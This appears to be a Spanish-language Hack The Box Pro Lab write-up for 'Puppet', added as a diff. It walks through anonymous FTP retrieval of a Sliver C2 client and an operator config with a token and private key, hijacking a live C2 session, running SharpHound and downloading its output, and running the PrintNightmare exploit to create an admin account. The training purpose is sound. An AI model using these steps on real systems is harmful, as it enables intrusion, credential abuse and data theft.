@@ -1,0 +1,371 @@
+---
+type: writeup
+title: Puppet
+description: ""
+lang: es
+draft: false
+image: ../../../../images/writeups/hackthebox/prolabs/puppet/puppet.png
+platform: hackthebox
+url: https://app.hackthebox.com/prolabs/Puppet
+difficulty: intermediate
+os: windows
+hints: []
+tags: []
+---
+
+```bash
+sudo nmap -p- -sS --min-rate 5000 -Pn -n -vv -oA nmap/10.13.38.33_allports 10.13.38.33
+```
+
+```plaintext
+PORT      STATE SERVICE   REASON
+21/tcp    open  ftp       syn-ack ttl 63
+22/tcp    open  ssh       syn-ack ttl 63
+8140/tcp  open  puppet    syn-ack ttl 63
+8443/tcp  open  https-alt syn-ack ttl 63
+31337/tcp open  Elite     syn-ack ttl 63
+```
+
+```bash
+nmap -p 21,22,8140,8443,31337 -sCV -oA nmap/10.13.38.33_openports 10.13.38.33
+```
+
+```plaintext
+PORT      STATE SERVICE        VERSION
+21/tcp    open  ftp            vsftpd 3.0.5
+| ftp-syst:
+|   STAT:
+| FTP server status:
+|      Connected to ::ffff:10.10.15.201
+|      Logged in as ftp
+|      TYPE: ASCII
+|      No session bandwidth limit
+|      Session timeout in seconds is 300
+|      Control connection is plain text
+|      Data connections will be plain text
+|      At session startup, client count was 2
+|      vsFTPd 3.0.5 - secure, fast, stable
+|_End of status
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+| -rw----r--    1 0        0            2119 Oct 11  2024 red_127.0.0.1.cfg
+|_-rwxr-xr-x    1 0        0        36515304 Oct 12  2024 sliver-client_linux
+22/tcp    open  ssh            OpenSSH 8.9p1 Ubuntu 3ubuntu0.11 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 e2:70:df:74:8c:ed:e9:81:46:16:e4:88:bc:7f:69:32 (ECDSA)
+|_  256 bf:f0:f1:8f:5b:66:93:9b:cb:8b:bc:78:37:b8:b8:3a (ED25519)
+8140/tcp  open  ssl/puppet?
+|_ssl-date: TLS randomness does not represent time
+8443/tcp  open  ssl/https-alt?
+| ssl-cert: Subject: commonName=0.0.0.0
+| Subject Alternative Name: IP Address:0.0.0.0
+| Not valid before: 2024-12-24T14:49:26
+|_Not valid after:  2027-12-24T14:49:26
+|_ssl-date: TLS randomness does not represent time
+31337/tcp open  ssl/Elite?
+| ssl-cert: Subject: commonName=multiplayer
+| Subject Alternative Name: DNS:multiplayer
+| Not valid before: 2024-05-11T12:31:48
+|_Not valid after:  2027-05-11T12:31:48
+|_ssl-date: TLS randomness does not represent time
+Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+```bash
+ftp 10.13.38.33
+```
+
+```bash
+ftp> ls
+```
+
+```plaintext
+-rw----r--    1 0        0            2119 Oct 11  2024 red_127.0.0.1.cfg
+-rwxr-xr-x    1 0        0        36515304 Oct 12  2024 sliver-client_linux
+```
+
+```bash
+ftp> prompt off
+Interactive mode off.
+ftp> mget *
+local: red_127.0.0.1.cfg remote: red_127.0.0.1.cfg
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for red_127.0.0.1.cfg (2119 bytes).
+226 Transfer complete.
+2119 bytes received in 0.0002 seconds (12.6723 Mbytes/s)
+local: sliver-client_linux remote: sliver-client_linux
+200 PORT command successful. Consider using PASV.
+150 Opening BINARY mode data connection for sliver-client_linux (36515304 bytes).
+226 Transfer complete.
+36515304 bytes received in 18.8473 seconds (1.8477 Mbytes/s)
+```
+
+```bash
+jq . red_127.0.0.1.cfg
+```
+
+```json
+{
+  "operator": "red",
+  "token": "bfbb238704ffecea42314144f4304fb67ffa216006c326fbee7318000e6b5542",
+  "lhost": "127.0.0.1",
+  "lport": 31337,
+  "ca_certificate": "-----BEGIN CERTIFICATE-----\nMIICJjCCAYegAwIBAgIRALAbBjNdSl14hX4alUTLmSMwCgYIKoZIzj0EAwQwFDES\nMBAGA1UEAxMJb3BlcmF0b3JzMB4XDTIzMTIyMjEyMjQ1OVoXDTI2MTIyMTEyMjQ1\nOVowFDESMBAGA1UEAxMJb3BlcmF0b3JzMIGbMBAGByqGSM49AgEGBSuBBAAjA4GG\nAAQAvedDJyjbi1l9OzQvw2IOAx8RVwsjUr+YVDuJ1cG3Hcpt//uSXlCp6/BnsArr\n4V8a59m6MRLg5M6+CEoJWnYTAQ4BmQn6/izlEWpcSUv6VGhNlZRG8P3MpbN2M0cV\nprZ5SFL3SAcXmQWENES/DhkNMT8sf4IwgTM+RA95YXXXwvY9Z/CjdzB1MA4GA1Ud\nDwEB/wQEAwICpDAdBgNVHSUEFjAUBggrBgEFBQcDAQYIKwYBBQUHAwIwDwYDVR0T\nAQH/BAUwAwEB/zAdBgNVHQ4EFgQUd7jHTZN0eWYzJ8Nt/va/fHFc1zgwFAYDVR0R\nBA0wC4IJb3BlcmF0b3JzMAoGCCqGSM49BAMEA4GMADCBiAJCARgKKjMFUmd8+tkR\nAJUH30ZpBuSHcDMPYsDaSstgVva1jzn9sI9Dlg5dpRU+8LaK2FXsXUCdlLaYrzIv\np7anvR5CAkIBmk//V/6OV0e1YQcAtg6vL1dBTWPPk6YpLJEicwm6q5DGWMNNHTd8\nhtyfLIKpSsaVXHJjH7kqIbmbuY86TpQo6X0=\n-----END CERTIFICATE-----\n",
+  "private_key": "-----BEGIN EC PRIVATE KEY-----\nMIHcAgEBBEIB/vSoY+G1wyjB1xfYo+LpZ9ov7hkQOePJrmq0rznSa/HPRraYjwLZ\nVmfQvD3uXdb3JK1XMKAKVxXnl0zs8QBYAgOgBwYFK4EEACOhgYkDgYYABACp3pUH\nvLKFjb3z/0/IhcHjgfoSKsXCoLuzprckfJfBmI03DP+2uKNqi6V5bpZkzfWWfYDh\nmjXjfY/nPR3lGVL4fwE5ftQMmGffEUaSlZ/MyEQQwZo/oUs6OiTdw0S4aa141bDG\n54CXsdaceGN98H9V1Yrv27S4jFH1D3VEUrCJbkrU5Q==\n-----END EC PRIVATE KEY-----\n",
+  "certificate": "-----BEGIN CERTIFICATE-----\nMIIB7zCCAVGgAwIBAgIQL7uHbxTos3ke9pRfj7CXwDAKBggqhkjOPQQDBDAUMRIw\nEAYDVQQDEwlvcGVyYXRvcnMwHhcNMjQwMTMwMTIzMjIyWhcNMjcwMTI5MTIzMjIy\nWjAOMQwwCgYDVQQDEwNyZWQwgZswEAYHKoZIzj0CAQYFK4EEACMDgYYABACp3pUH\nvLKFjb3z/0/IhcHjgfoSKsXCoLuzprckfJfBmI03DP+2uKNqi6V5bpZkzfWWfYDh\nmjXjfY/nPR3lGVL4fwE5ftQMmGffEUaSlZ/MyEQQwZo/oUs6OiTdw0S4aa141bDG\n54CXsdaceGN98H9V1Yrv27S4jFH1D3VEUrCJbkrU5aNIMEYwDgYDVR0PAQH/BAQD\nAgWgMBMGA1UdJQQMMAoGCCsGAQUFBwMCMB8GA1UdIwQYMBaAFHe4x02TdHlmMyfD\nbf72v3xxXNc4MAoGCCqGSM49BAMEA4GLADCBhwJCAQrEErqmcDVO22Ze6caAd5+F\n4nrwq/o1NC1nNODRspipprdjB4/vQMt98PiA2cO9Ayql33rHBNky4IweHdieD4Ws\nAkFQEbWoqRsVhxGAcqmdLI76PyazW1pMi5Rge0UMLQ4mxB4lQ+yKS9qu5pWx3WKz\nsXraOydUfKNpOYdscD/i2TX7fg==\n-----END CERTIFICATE-----\n"
+}
+```
+
+Modificar la key `lhost` del archivo `red_127.0.0.1.cfg` por la IP del objetivo `10.13.38.33`.
+
+Importé el archivo de configuración.
+
+```bash
+./sliver-client_linux import red_127.0.0.1.cfg
+2026/12/04 14:56:24 Saved new client config to: /home/melvin/.sliver-client/configs/red_10.13.38.33.cfg
+```
+
+Conectarse al C2
+
+```bash
+./sliver-client_linux
+Connecting to 10.13.38.33:31337 ...
+
+    ███████╗██╗     ██╗██╗   ██╗███████╗██████╗
+    ██╔════╝██║     ██║██║   ██║██╔════╝██╔══██╗
+    ███████╗██║     ██║██║   ██║█████╗  ██████╔╝
+    ╚════██║██║     ██║╚██╗ ██╔╝██╔══╝  ██╔══██╗
+    ███████║███████╗██║ ╚████╔╝ ███████╗██║  ██║
+    ╚══════╝╚══════╝╚═╝  ╚═══╝  ╚══════╝╚═╝  ╚═╝
+
+All hackers gain jump-start
+[*] Server v1.5.42 - 85b0e870d05ec47184958dbcb871ddee2eb9e3df
+[*] Welcome to the sliver shell, please type 'help' for options
+
+[*] Check for updates with the 'update' command
+
+sliver >
+```
+
+Gracias a una búsqueda en internet y al menú de ayuda encuentro como conectarme a una sesión.
+
+```bash
+sliver > sessions
+
+ ID         Name             Transport   Remote Address       Hostname   Username             Operating System   Locale   Last Message                               Health
+========== ================ =========== ==================== ========== ==================== ================== ======== ========================================== =========
+ 6e70e15a   BLUSHING_ERROR   mtls        172.16.40.50:49864   File01     PUPPET\bruce.smith   windows/amd64      en-US    Fri Dec  4 15:38:34 -03 2026 (1m25s ago)   [ALIVE]
+ b18ea174   BLUSHING_ERROR   mtls        172.16.40.50:52902   File01     PUPPET\bruce.smith   windows/amd64      en-US    Fri Dec  4 15:38:25 -03 2026 (1m34s ago)   [ALIVE]
+```
+
+```bash
+sliver > sessions -i 6e70e15a
+
+[*] Active session BLUSHING_ERROR (6e70e15a)
+```
+
+```bash
+sliver (BLUSHING_ERROR) > shell
+
+? This action is bad OPSEC, are you an adult? Yes
+
+[*] Wait approximately 10 seconds after exit, and press <enter> to continue
+[*] Opening shell tunnel (EOF to exit) ...
+
+[*] Started remote shell with pid 4576
+
+PS C:\temp>
+```
+
+```powershell
+PS C:\Temp> cd ..
+cd ..
+PS C:\> dir
+dir
+
+
+    Directory: C:\
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----        10/12/2024   1:26 AM                Files
+d-----          9/3/2025   3:43 PM                inetpub
+d-----          5/8/2021   1:20 AM                PerfLogs
+d-r---          9/3/2025   3:10 PM                Program Files
+d-----          5/8/2021   2:40 AM                Program Files (x86)
+d-----         12/4/2026   5:17 AM                Temp
+d-r---         12/4/2026   5:17 AM                Users
+d-----          9/3/2025   3:47 PM                Windows
+
+
+PS C:\> cd Users
+cd Users
+PS C:\Users> dir
+dir
+
+
+    Directory: C:\Users
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----         9/25/2024  10:23 PM                Administrator
+d-----        10/11/2024   7:12 AM                Administrator.PUPPET
+d-----        10/11/2024   7:07 AM                bruce.smith
+d-----         12/4/2026   5:17 AM                cyberadmin
+d-r---         9/25/2024  10:23 PM                Public
+d-----        10/11/2024   6:30 AM                svc_inventory_win
+
+
+PS C:\Users> cd bruce.smith
+cd bruce.smith
+PS C:\Users\bruce.smith> dir Desktop
+dir Desktop
+
+
+    Directory: C:\Users\bruce.smith\Desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         4/22/2025  11:44 PM             40 flag.txt
+-a----        10/11/2024   7:07 AM           2312 Microsoft Edge.lnk
+
+
+PS C:\Users\bruce.smith> type Desktop\flag.txt
+type Desktop\flag.txt
+```
+
+### Sleep flag
+
+<Callout type="success" title="Sleep flag">
+
+    PUP**********************************36}
+
+</Callout>
+
+[https://github.com/specterops/sharphound](https://github.com/specterops/sharphound)
+
+```bash
+sliver (BLUSHING_ERROR) > upload sharphound/SharpHound.exe
+```
+
+```powershell
+PS C:\Users\bruce.smith\Desktop> .\SharpHound.exe --CollectionMethods All
+.\SharpHound.exe --CollectionMethods All
+2026-12-04T11:30:49.7217260-08:00|INFORMATION|This version of SharpHound is compatible with the 5.0.0 Release of BloodHound
+2026-12-04T11:30:49.7375778-08:00|INFORMATION|SharpHound Version: 2.18.0.0
+2026-12-04T11:30:49.7375778-08:00|INFORMATION|SharpHound Common Version: 4.9.2.0
+2026-12-04T11:30:49.8941729-08:00|INFORMATION|Resolved Collection Methods: Group, LocalAdmin, GPOLocalGroup, Session, LoggedOn, Trusts, ACL, Container, RDP, ObjectProps, DCOM, SPNTargets, PSRemote, UserRights, CARegistry, DCRegistry, CertServices, LdapServices, WebClientService, SmbInfo, NTLMRegistry, Site, AzureRegistry
+2026-12-04T11:30:49.9415607-08:00|INFORMATION|Initializing SharpHound at 11:30 AM on 12/4/2026
+2026-12-04T11:30:49.9732943-08:00|INFORMATION|Resolved current domain to puppet.vl
+2026-12-04T11:30:50.3800189-08:00|INFORMATION|Loaded cache with stats: 16 ID to type mappings.
+ 0 name to SID mappings.
+ 2 machine sid mappings.
+ 3 sid to domain mappings.
+ 0 global catalog mappings.
+2026-12-04T11:30:50.4112643-08:00|INFORMATION|Flags: Group, LocalAdmin, GPOLocalGroup, Session, LoggedOn, Trusts, ACL, Container, RDP, ObjectProps, DCOM, SPNTargets, PSRemote, UserRights, CARegistry, DCRegistry, CertServices, LdapServices, WebClientService, SmbInfo, NTLMRegistry, Site, AzureRegistry
+2026-12-04T11:30:50.5375385-08:00|INFORMATION|Beginning LDAP search for puppet.vl
+2026-12-04T11:30:50.5493650-08:00|INFORMATION|Collecting AdminSDHolder data for puppet.vl
+2026-12-04T11:30:50.6003629-08:00|INFORMATION|AdminSDHolder ACL hash 6525547237F2628C1251E427C103E72FFFAB0244 calculated for puppet.vl.
+2026-12-04T11:30:50.7571030-08:00|INFORMATION|[CommonLib ACLProc]Building GUID Cache for PUPPET.VL
+2026-12-04T11:30:51.1324811-08:00|INFORMATION|Beginning LDAP search for puppet.vl Configuration NC
+2026-12-04T11:30:51.3985488-08:00|INFORMATION|Producer has finished, closing LDAP channel
+2026-12-04T11:30:51.3985488-08:00|INFORMATION|LDAP channel closed, waiting for consumers
+2026-12-04T11:30:51.8368504-08:00|INFORMATION|Consumers finished, closing output channel
+Closing writers
+2026-12-04T11:30:51.8528765-08:00|INFORMATION|Output channel closed, waiting for output task to complete
+2026-12-04T11:30:52.0400457-08:00|INFORMATION|Status: 333 objects finished (+333 333)/s -- Using 45 MB RAM
+2026-12-04T11:30:52.0400457-08:00|INFORMATION|Enumeration finished in 00:00:01.5110946
+2026-12-04T11:30:52.1182827-08:00|INFORMATION|Saving cache with stats: 19 ID to type mappings.
+ 2 name to SID mappings.
+ 2 machine sid mappings.
+ 4 sid to domain mappings.
+ 0 global catalog mappings.
+2026-12-04T11:30:52.1210355-08:00|INFORMATION|SharpHound Enumeration Completed at 11:30 AM on 12/4/2026! Happy Graphing!
+```
+
+```bash
+sliver (BLUSHING_ERROR) > ls
+
+C:\Users\bruce.smith\Desktop (7 items, 1.5 MiB)
+===============================================
+-rw-rw-rw-  20261204113050_BloodHound.zip                         36.4 KiB   Fri Dec 04 11:30:52 -0800 2026
+-rw-rw-rw-  desktop.ini                                           282 B      Fri Oct 11 06:07:58 -0800 2024
+-rw-rw-rw-  flag.txt                                              40 B       Tue Apr 22 22:44:48 -0800 2025
+-rw-rw-rw-  M2ZhNGQzOWMtMjJiNy00YzlhLTgxM2QtOWQ0MDBiZmNlYjU3.bin  1.8 KiB    Fri Dec 04 11:30:52 -0800 2026
+-rw-rw-rw-  Microsoft Edge.lnk                                    2.3 KiB    Fri Oct 11 06:07:59 -0800 2024
+-rw-rw-rw-  SharpHound.exe                                        1.3 MiB    Fri Dec 04 11:25:57 -0800 2026
+-rw-rw-rw-  userspublicCVE-2021-34527.ps1                         174.4 KiB  Fri Dec 04 11:32:50 -0800 2026
+
+
+sliver (BLUSHING_ERROR) > download 20261204113050_BloodHound.zip
+```
+
+```bash
+PS C:\Users\bruce.smith\Desktop> . .\userspublicCVE-2021-34527.ps1
+. .\userspublicCVE-2021-34527.ps1
+PS C:\Users\bruce.smith\Desktop> Invoke-Nightmare
+Invoke-Nightmare
+[+] using default new user: adm1n
+[+] using default new password: P@ssw0rd
+[+] created payload at C:\Users\bruce.smith\AppData\Local\Temp\nightmare.dll
+[+] using pDriverPath = "C:\Windows\System32\DriverStore\FileRepository\ntprint.inf_amd64_0a3468baaae9fedd\Amd64\mxdwdrv.dll"
+[+] added user  as local administrator
+[+] deleting payload from C:\Users\bruce.smith\AppData\Local\Temp\nightmare.dll
+```
+
+```powershell
+PS C:\Users\bruce.smith\Desktop> Get-Process | Select-Object Name, Id, Path
+
+puppet-update           5024 C:\ProgramData\Puppet\puppet-update.exe
+```
+
+```powershell
+sliver (BLUSHING_ERROR) > runas -u adm1n -P "P@ssw0rd" -p "C:\ProgramData\Puppet\puppet-update.exe"
+
+[*] Successfully ran C:\ProgramData\Puppet\puppet-update.exe  on BLUSHING_ERROR
+
+[*] Beacon 18e301a6 BLUSHING_ERROR - 172.16.40.50:53997 (File01) - windows/amd64 - Fri, 04 Dec 2026 17:41:28 -03
+```
+
+```powershell
+sliver (BLUSHING_ERROR) > armory install sa-whoami
+
+[*] Installing extension 'coff-loader' (v1.0.16) ... done!
+[*] Installing extension 'sa-whoami' (v0.0.32) ... done!
+
+sliver (BLUSHING_ERROR) > sa-whoami
+
+[*] Tasked beacon BLUSHING_ERROR (36b6b71f)
+
+[+] BLUSHING_ERROR completed task 36b6b71f
+
+[*] Successfully executed sa-whoami (coff-loader)
+[*] Got output:
+
+UserName		SID
+====================== ====================================
+PUPPET\bruce.smith	S-1-5-21-3066630505-2324057459-3046381011-1126
+
+
+GROUP INFORMATION                                 Type                     SID                                          Attributes
+================================================= ===================== ============================================= ==================================================
+PUPPET\Domain Users                               Group                    S-1-5-21-3066630505-2324057459-3046381011-513 Mandatory group, Enabled by default, Enabled group,
+Everyone                                          Well-known group         S-1-1-0                                       Mandatory group, Enabled by default, Enabled group,
+BUILTIN\Users                                     Alias                    S-1-5-32-545                                  Mandatory group, Enabled by default, Enabled group,
+NT AUTHORITY\INTERACTIVE                          Well-known group         S-1-5-4                                       Mandatory group, Enabled by default, Enabled group,
+CONSOLE LOGON                                     Well-known group         S-1-2-1                                       Mandatory group, Enabled by default, Enabled group,
+NT AUTHORITY\Authenticated Users                  Well-known group         S-1-5-11                                      Mandatory group, Enabled by default, Enabled group,
+NT AUTHORITY\This Organization                    Well-known group         S-1-5-15                                      Mandatory group, Enabled by default, Enabled group,
+LOCAL                                             Well-known group         S-1-2-0                                       Mandatory group, Enabled by default, Enabled group,
+PUPPET\employees                                  Group                    S-1-5-21-3066630505-2324057459-3046381011-1105 Mandatory group, Enabled by default, Enabled group,
+Authentication authority asserted identity        Well-known group         S-1-18-1                                      Mandatory group, Enabled by default, Enabled group,
+Mandatory Label\Medium Mandatory Level            Label                    S-1-16-8192                                   Mandatory group, Enabled by default, Enabled group,
+
+
+Privilege Name                Description                                       State
+============================= ================================================= ===========================
+SeChangeNotifyPrivilege       Bypass traverse checking                          Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set                    Disabled
+```
